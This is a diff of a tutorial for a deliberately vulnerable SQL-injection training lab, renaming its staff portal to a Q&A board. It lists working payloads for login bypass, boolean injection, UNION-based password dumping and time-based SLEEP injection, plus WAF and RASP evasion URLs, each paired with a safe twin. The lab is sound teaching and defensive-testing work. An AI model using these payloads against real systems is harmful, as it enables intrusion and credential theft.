@@ -1,13 +1,13 @@
 # Cardinal Phase 1 — Tutorial
 
-A step-by-step walkthrough of the SQL-injection lab: start it, browse the portal,
+A step-by-step walkthrough of the SQL-injection lab: start it, browse the Q&A board,
 generate benign traffic, run the attacks (automated **and** by hand in your
 browser), and find the captured evidence.
 
 - **What's in scope:** this tutorial walks the **SQL injection** flows (login +
-  directory search), with a benign twin on every route. The webapp also exposes
+  question search), with a benign twin on every route. The webapp also exposes
   the **XSS** sinks (reflected on `/search`, stored on `/profile` and
-  `/records/<id>`) and the **insecure-deserialization** import (`/settings`,
+  `/questions/<id>`) and the **insecure-deserialization** import (`/settings`,
   forwarded to `desersvc`) — see the README's "XSS and deserialization surfaces"
   for how to exercise those. Dedicated XSS/deser *attacker tooling* (XSStrike,
   ysoserial/pickle) is a later-phase add. The **WAF is live** (Coraza + OWASP CRS
@@ -67,8 +67,8 @@ not by any firewall rule — is the whole point of the testbed.
 | # | Node | Address(es) | Segment | Role |
 |---|------|-------------|---------|------|
 | 1 | **proxy** | 172.30.0.10 / 172.31.0.10 | both | Caddy reverse proxy running the **Coraza WAF (OWASP CRS)**. The only node on both segments → the enforced choke point. `:80` **blocks**, `:8080` **logs-only**. |
-| 2 | **webapp** | 172.31.0.20 | appnet | The Flask staff portal (gunicorn :5000) — the **system under test**. Holds the SQLi/XSS/deser sinks and every `?impl` / `?rasp` / `?decode` / … toggle. |
-| 3 | **db** | 172.31.0.30 | appnet | MariaDB with the seeded `portal` database (users, directory, comments). What the injections read. |
+| 2 | **webapp** | 172.31.0.20 | appnet | The Flask Q&A board (gunicorn :5000) — the **system under test**. Holds the SQLi/XSS/deser sinks and every `?impl` / `?rasp` / `?decode` / … toggle. |
+| 3 | **db** | 172.31.0.30 | appnet | MariaDB with the seeded `portal` database (users, questions, answers). What the injections read. |
 | 4 | **cache** | 172.31.0.31 | appnet | Redis; stores the webapp's serialized session blobs. |
 | 5 | **desersvc** | 172.31.0.32 | appnet | Object-reconstruction service (:8090) the webapp forwards imported objects to — the insecure-deserialization sink. |
 | 6 | **oobsvc** | 172.31.0.40 | appnet | DNS collector; the **out-of-band exfiltration** target for the OOB-SQLi scenario. The egress-control defense is exactly what cuts the db's reach to it. |
@@ -197,7 +197,7 @@ appear **interleaved with Locust's benign requests on the same `/search` and
 After `run_sqli.sh`, the loot is on the attacker node:
 
 ```bash
-ls /tmp/sqlmap-output/172.30.0.10/dump/portal/     # users.csv, directory.csv, comments.csv
+ls /tmp/sqlmap-output/172.30.0.10/dump/portal/     # users.csv, questions.csv, answers.csv
 cat /tmp/sqlmap-output/172.30.0.10/dump/portal/users.csv   # includes plaintext passwords
 ```
 
@@ -230,9 +230,9 @@ you the SQL that ran.
 
 ### 7b. Boolean injection (search box)
 
-- In **Directory**, search for: `' OR '1'='1`
-- **Expect:** the whole directory (all 17 people) comes back even though that's
-  not a real name. The page shows the executed SQL with your `OR '1'='1'` clause.
+- In **Questions**, search for: `' OR '1'='1`
+- **Expect:** every question (all 8) comes back even though that's not a real
+  keyword. The page shows the executed SQL with your `OR '1'='1'` clause.
 - **Safe twin:** append `&impl=param` to the URL (e.g.
   `http://localhost:8080/search?q=' OR '1'='1&impl=param`) → **0 results**; the
   input is treated as a literal name.
@@ -272,9 +272,9 @@ you the SQL that ran.
 | Where | Type in | Expect |
 |---|---|---|
 | Login → Username | `' OR '1'='1' -- -` | logged in without a password |
-| Directory search | `' OR '1'='1` | all 17 people returned |
-| Directory search | `zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -` | usernames + **passwords** in the table |
-| Directory search | `zzz' UNION SELECT SLEEP(3),2,3,4,5,6,7-- -` | ~3s delay |
+| Question search | `' OR '1'='1` | all 8 questions returned |
+| Question search | `zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -` | usernames + **passwords** in the table |
+| Question search | `zzz' UNION SELECT SLEEP(3),2,3,4,5,6,7-- -` | ~3s delay |
 | URL, any search | add `&impl=param` | injection neutralized (safe path) |
 
 > Comment style: use `-- -` (dash, space, dash) in the search box and login form.
@@ -308,12 +308,12 @@ Use the **detection URL (`:8081`)** so the 403 you see is **RASP's**, not CRS's.
 |---|---|
 | `http://localhost:8081/search?q=' OR '1'='1&rasp=block` | **403 — "[RASP] blocked: input added query structure"**, printing the *intended* vs *final* query shape. The value added a boolean clause, so the skeletons differ. |
 | `http://localhost:8081/search?q=' OR '1'='1&rasp=detect` | **all rows (200)** — RASP only *logs* here (verdict appended to `/shared/rasp_audit.log`), so you see what it would have blocked. |
-| `http://localhost:8081/search?q=Alice&rasp=block` | **Alice's row** — a real search keeps the intended shape, so RASP allows it. It blocks *structure*, not values. |
+| `http://localhost:8081/search?q=SQL&rasp=block` | **the matching questions** — a real search keeps the intended shape, so RASP allows it. It blocks *structure*, not values. |
 | `http://localhost:8081/search?q=zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -&impl=proc&rasp=block` | **usernames + passwords still leak** — the documented blind spot: RASP can't see SQL built *inside* the DB (`impl=proc`). |
 
 **One-line story:** `rasp=block` turns every value-position injection on `/search`
 and `/login` into a 403 at the DB call — *regardless of the WAF* — but it
-deliberately does not cover the stored-proc or second-order (`/myteam`) paths
+deliberately does not cover the stored-proc or second-order (`/feed`) paths
 (see `RUNBOOK.md` §4.4).
 
 ### Task 2 — alternate / multi-encoding WAF evasion (reference §3)
